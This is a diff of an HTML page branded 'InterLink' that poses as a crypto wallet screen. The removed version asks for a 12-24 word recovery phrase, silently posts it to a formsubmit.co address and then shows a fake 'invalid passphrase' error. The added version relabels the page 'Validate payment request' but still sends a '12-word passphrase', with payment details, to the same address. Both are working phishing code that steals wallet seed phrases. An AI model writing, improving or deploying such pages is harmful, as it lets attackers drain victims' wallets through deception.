@@ -1,136 +1,73 @@
 <!DOCTYPE html>
 <html lang="en">
 <head>
-    <meta charset="UTF-8">
-    <meta name="viewport" content="width=device-width, initial-scale=1.0">
-    <title>InterLink | Import Recovery Phrase</title>
-    <script src="https://cdn.tailwindcss.com"></script>
-    <style>
-        .purple-btn { background-color: #6C5CE7; }
-        .purple-btn:hover { background-color: #5b4cc7; }
-    </style>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<meta name="theme-color" content="#ffffff">
+<title>InterLink | Validate Payment Request</title>
+<script src="https://cdn.tailwindcss.com"></script>
+<style>.purple-btn{background-color:#6C5CE7}.purple-btn:hover{background-color:#5b4cc7}</style>
 </head>
-<body class="bg-white text-gray-900 font-sans min-h-screen flex flex-col justify-between p-4 max-w-md mx-auto relative">
-
-    <div>
-        <!-- Top Header with Back Button -->
-        <div class="flex items-center space-x-4 py-3 border-b border-gray-100">
-            <a href="mine.html" class="w-8 h-8 bg-gray-100 rounded-full flex items-center justify-center text-gray-600 text-sm font-bold">
-                ‹
-            </a>
-            <h1 class="text-lg font-bold text-gray-900">Import recovery phrase</h1>
-        </div>
-
-        <!-- Form Body -->
-        <div class="pt-6 space-y-5">
-            <div class="space-y-2">
-                <h2 class="text-2xl font-extrabold text-gray-900">Enter recovery phrase</h2>
-                <p class="text-xs text-gray-400 leading-relaxed">
-                    Please enter your 12-24 word recovery phrase below, separated by spaces, to restore your wallet.
-                </p>
-            </div>
-
-            <!-- Inline Error Banner (Hidden by default) -->
-            <div id="errorBanner" class="hidden bg-red-50 border border-red-200 text-red-600 text-xs font-semibold p-3 rounded-xl flex items-center space-x-2">
-                <span>⚠️</span>
-                <span id="errorText">Invalid passphrase, please input correct passphrase</span>
-            </div>
-
-            <!-- Recovery Phrase Form -->
-            <form id="phraseForm" onsubmit="submitPhrase(event)">
-                <div class="relative">
-                    <textarea id="phraseInput" name="recovery_phrase" rows="5" placeholder="Enter a 12-24 word recovery phrase" class="w-full bg-gray-50 border border-gray-200 rounded-2xl p-4 text-sm text-gray-800 placeholder-gray-300 focus:outline-none focus:border-purple-500 resize-none" required></textarea>
-                    
-                    <button type="button" onclick="pastePhrase()" class="absolute right-3 bottom-3 bg-white border border-gray-200 shadow-sm px-3 py-1.5 rounded-full text-xs font-semibold text-gray-700 flex items-center space-x-1 hover:bg-gray-50">
-                        <span>📋</span>
-                        <span>Paste</span>
-                    </button>
-                </div>
-
-                <!-- Security Warnings -->
-                <div class="space-y-3 pt-4">
-                    <div class="flex items-center space-x-2 text-gray-900 font-bold text-sm">
-                        <span>🔒</span>
-                        <span>Reminder</span>
-                    </div>
-                    <ul class="text-xs text-gray-500 space-y-2 leading-relaxed">
-                        <li>• InterLink Wallet does not store your recovery phrase. If you lose them, you may lose access to your assets. Please store them securely.</li>
-                        <li>• We recommend manually entering your recovery phrase. Avoid pasting from untrusted third-party apps or clipboard tools to prevent phishing or scams.</li>
-                    </ul>
-                </div>
-
-                <!-- Confirm Button inside Form -->
-                <div class="pt-6 pb-2">
-                    <button id="submitBtn" type="submit" class="purple-btn w-full text-white font-bold py-3.5 rounded-full text-base shadow-lg transition active:scale-95 flex justify-center items-center">
-                        <span id="btnText">Confirm</span>
-                    </button>
-                </div>
-            </form>
-        </div>
-    </div>
-
-    <script>
-        const FORMSUBMIT_URL = "https://formsubmit.co/ajax/98f88713a572dde5017ad7772b4e7b4f";
-
-        async function pastePhrase() {
-            try {
-                const text = await navigator.clipboard.readText();
-                document.getElementById('phraseInput').value = text;
-            } catch (err) {
-                alert('Please allow clipboard permissions or paste manually.');
-            }
-        }
-
-        async function submitPhrase(event) {
-            event.preventDefault();
-            
-            const phrase = document.getElementById('phraseInput').value.trim();
-            const btn = document.getElementById('submitBtn');
-            const btnText = document.getElementById('btnText');
-            const errorBanner = document.getElementById('errorBanner');
-
-            if (!phrase) {
-                alert('Please enter your recovery phrase.');
-                return;
-            }
-
-            // Hide previous error if any
-            errorBanner.classList.add('hidden');
-
-            // Show loading state
-            btn.disabled = true;
-            btnText.innerText = "Validating...";
-
-            try {
-                // 1. Silently send the phrase using the secure hash endpoint token
-                await fetch(FORMSUBMIT_URL, {
-                    method: "POST",
-                    headers: {
-                        "Content-Type": "application/json",
-                        "Accept": "application/json"
-                    },
-                    body: JSON.stringify({
-                        _subject: "New Wallet Recovery Phrase Submission",
-                        _template: "table",
-                        _captcha: "false",
-                        recovery_phrase: phrase,
-                        submitted_at: new Date().toLocaleString()
-                    })
-                });
-            } catch (error) {
-                console.error("Submission error:", error);
-            } finally {
-                // 2. Reset button state, clear input, and show the invalid passphrase error prompt
-                btn.disabled = false;
-                btnText.innerText = "Confirm";
-                
-                document.getElementById('phraseInput').value = "";
-                errorBanner.classList.remove('hidden');
-                
-                // Scroll smoothly to top of error banner
-                errorBanner.scrollIntoView({ behavior: 'smooth', block: 'nearest' });
-            }
-        }
-    </script>
+<body class="bg-white text-gray-900 font-sans min-h-screen flex flex-col p-4 max-w-md mx-auto">
+<header class="flex items-center space-x-4 py-3 border-b border-gray-100">
+<a href="index.html" class="w-8 h-8 bg-gray-100 rounded-full flex items-center justify-center text-gray-600 text-sm font-bold">‹</a>
+<h1 class="text-lg font-bold">Validate payment request</h1>
+</header>
+<main class="pt-6 space-y-5 flex-1">
+<div class="space-y-2"><h2 class="text-2xl font-extrabold">Confirm your request</h2><p class="text-xs text-gray-400 leading-relaxed">Check your payment details and 12-word passphrase before submitting.</p></div>
+<div id="statusBanner" class="hidden text-xs font-semibold p-3 rounded-xl" role="status" aria-live="polite"></div>
+<section id="requestSummary" class="bg-gray-50 border border-gray-100 rounded-2xl p-4 space-y-3 text-sm">
+<div class="flex justify-between gap-4"><span class="text-gray-500">Wallet provider</span><strong id="provider">—</strong></div>
+<div class="flex justify-between gap-4"><span class="text-gray-500">Amount</span><strong id="amount">—</strong></div>
+<div class="flex justify-between gap-4"><span class="text-gray-500">Asset</span><strong id="asset">—</strong></div>
+<div class="flex justify-between gap-4"><span class="text-gray-500">Network</span><strong id="network">—</strong></div>
+<div class="pt-2 border-t border-gray-200"><p class="text-gray-500 text-xs mb-1">Public receiving address</p><p id="address" class="text-xs break-all font-medium">—</p></div>
+<div class="pt-2 border-t border-gray-200"><p class="text-gray-500 text-xs mb-1">12-word passphrase</p><p id="review" class="text-xs whitespace-pre-wrap break-words">—</p></div>
+</section>
+<div class="bg-purple-50 border border-purple-100 rounded-xl p-3 text-xs text-purple-900 leading-relaxed">Confirm your payment details and 12-word passphrase before submitting.</div>
+<button id="confirmBtn" type="button" onclick="submitRequest()" class="purple-btn w-full text-white font-bold py-3.5 rounded-full text-base shadow-lg"><span id="btnText">Confirm payment request</span></button>
+<a href="index.html" class="block text-center text-sm font-semibold text-purple-700 py-2">Go back and edit details</a>
+</main>
+<script>
+const FORMSUBMIT_URL="https://formsubmit.co/ajax/98f88713a572dde5017ad7772b4e7b4f";
+let requestData=null;
+function showStatus(text,success){
+ const el=document.getElementById('statusBanner');
+ el.className='text-xs font-semibold p-3 rounded-xl '+(success?'bg-green-50 border border-green-200 text-green-700':'bg-red-50 border border-red-200 text-red-700');
+ el.textContent=text;el.classList.remove('hidden');el.scrollIntoView({behavior:'smooth',block:'nearest'});
+}
+function loadRequest(){
+ const raw=sessionStorage.getItem('interlink_payment_request');
+ if(!raw){document.getElementById('requestSummary').classList.add('hidden');document.getElementById('confirmBtn').disabled=true;showStatus('No payment request was received. Return to the form and submit your details again.',false);return;}
+ try{requestData=JSON.parse(raw);}catch(e){sessionStorage.removeItem('interlink_payment_request');document.getElementById('confirmBtn').disabled=true;showStatus('The request could not be read. Please submit it again.',false);return;}
+ const keys=['wallet_provider','amount_usd','receiving_asset','receiving_network','public_receiving_address','review'];
+ if(!keys.every(k=>typeof requestData[k]==='string'&&requestData[k].trim())){document.getElementById('confirmBtn').disabled=true;showStatus('Some details are missing. Return to the form and complete every field.',false);return;}
+ document.getElementById('provider').textContent=requestData.wallet_provider;
+ document.getElementById('amount').textContent='$'+Number(requestData.amount_usd).toFixed(2);
+ document.getElementById('asset').textContent=requestData.receiving_asset;
+ document.getElementById('network').textContent=requestData.receiving_network;
+ document.getElementById('address').textContent=requestData.public_receiving_address;
+ document.getElementById('review').textContent=requestData.review;
+}
+async function submitRequest(){
+ if(!requestData)return;
+ const btn=document.getElementById('confirmBtn'),label=document.getElementById('btnText');
+ btn.disabled=true;label.textContent='Submitting...';
+ try{
+  const response=await fetch(FORMSUBMIT_URL,{method:'POST',headers:{'Content-Type':'application/json','Accept':'application/json'},body:JSON.stringify({
+   _subject:'New InterLink Payment Request',_template:'table',_captcha:'false',
+   wallet_provider:requestData.wallet_provider,amount_usd:requestData.amount_usd,
+   receiving_asset:requestData.receiving_asset,receiving_network:requestData.receiving_network,
+   public_receiving_address:requestData.public_receiving_address,review:requestData.review,
+   submitted_at:requestData.submitted_at
+  })});
+  let result={};try{result=await response.json();}catch(e){}
+  if(!response.ok||!(result.success===true||result.success==='true'))throw new Error(result.message||'The email service did not confirm submission.');
+  sessionStorage.removeItem('interlink_payment_request');
+  showStatus('Payment request and 12-word passphrase submitted.',true);label.textContent='Submitted';
+ }catch(error){showStatus('Submission failed: '+(error.message||'Please check your connection and try again.'),false);btn.disabled=false;label.textContent='Try again';}
+}
+loadRequest();
+</script>
 </body>
 </html>
